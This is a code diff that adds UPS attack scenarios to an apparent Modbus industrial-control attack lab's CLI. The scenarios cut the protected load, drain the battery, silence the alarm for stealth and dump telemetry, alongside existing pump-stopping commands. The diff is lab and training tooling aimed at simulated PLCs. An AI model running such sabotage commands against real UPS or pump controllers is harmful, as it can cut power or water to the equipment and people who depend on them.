@@ -43,6 +43,14 @@ VFD water pump (defaults to the VFD port):
     python -m pwn_modbus.attacker vfd-stop         # stop the pump (cut the water)
     python -m pwn_modbus.attacker vfd-restore      # reset to safe defaults
 
+UPS (defaults to the UPS port):
+
+    python -m pwn_modbus.attacker ups-dump         # read the UPS (no auth)
+    python -m pwn_modbus.attacker ups-kill         # open the output relay -> cut the load
+    python -m pwn_modbus.attacker ups-drain        # charger off + self-test -> empty the battery
+    python -m pwn_modbus.attacker ups-silence      # mute the alarm (stealth)
+    python -m pwn_modbus.attacker ups-restore      # reset to safe defaults
+
 All scenarios target the local, simulated PLCs in this lab. Using them against any
 system you do not own and have permission to test is illegal.
 """
@@ -53,7 +61,15 @@ import argparse
 import asyncio
 
 from .. import config
-from . import exploits, hp_exploits, meter_exploits, mvhr_exploits, recon, vfd_exploits
+from . import (
+    exploits,
+    hp_exploits,
+    meter_exploits,
+    mvhr_exploits,
+    recon,
+    ups_exploits,
+    vfd_exploits,
+)
 
 _HP_SCENARIOS = {
     "hp-dump",
@@ -84,6 +100,13 @@ _VFD_SCENARIOS = {
     "vfd-shortcycle",
     "vfd-stop",
     "vfd-restore",
+}
+_UPS_SCENARIOS = {
+    "ups-dump",
+    "ups-kill",
+    "ups-drain",
+    "ups-silence",
+    "ups-restore",
 }
 
 
@@ -162,6 +185,14 @@ def main() -> None:
     sub.add_parser("vfd-shortcycle", help="zero the minimum run time so the motor short-cycles")
     sub.add_parser("vfd-stop", help="stop the pump (cut the water supply)")
     sub.add_parser("vfd-restore", help="reset the VFD drive to safe defaults")
+    # UPS.
+    sub.add_parser("ups-dump", help="read all UPS telemetry and controls")
+    sub.add_parser("ups-kill", help="open the output relay to cut the protected load")
+    sub.add_parser(
+        "ups-drain", help="disable the charger and force a self-test to drain the battery"
+    )
+    sub.add_parser("ups-silence", help="mute the audible alarm")
+    sub.add_parser("ups-restore", help="reset the UPS to safe defaults")
 
     args = parser.parse_args()
 
@@ -173,6 +204,8 @@ def main() -> None:
         defaults = (config.MVHR_HOST, config.MVHR_PORT, config.MVHR_UNIT_ID)
     elif args.scenario in _VFD_SCENARIOS:
         defaults = (config.VFD_HOST, config.VFD_PORT, config.VFD_UNIT_ID)
+    elif args.scenario in _UPS_SCENARIOS:
+        defaults = (config.UPS_HOST, config.UPS_PORT, config.UPS_UNIT_ID)
     else:
         defaults = (config.PLC_HOST, config.PLC_PORT, config.PLC_UNIT_ID)
     host = args.host if args.host is not None else defaults[0]
@@ -211,6 +244,11 @@ def main() -> None:
         "vfd-shortcycle": lambda: vfd_exploits.shortcycle(host, port, unit),
         "vfd-stop": lambda: vfd_exploits.stop(host, port, unit),
         "vfd-restore": lambda: vfd_exploits.restore(host, port, unit),
+        "ups-dump": lambda: ups_exploits.dump(host, port, unit),
+        "ups-kill": lambda: ups_exploits.kill(host, port, unit),
+        "ups-drain": lambda: ups_exploits.drain(host, port, unit),
+        "ups-silence": lambda: ups_exploits.silence(host, port, unit),
+        "ups-restore": lambda: ups_exploits.restore(host, port, unit),
     }[args.scenario]
     asyncio.run(coro())
 
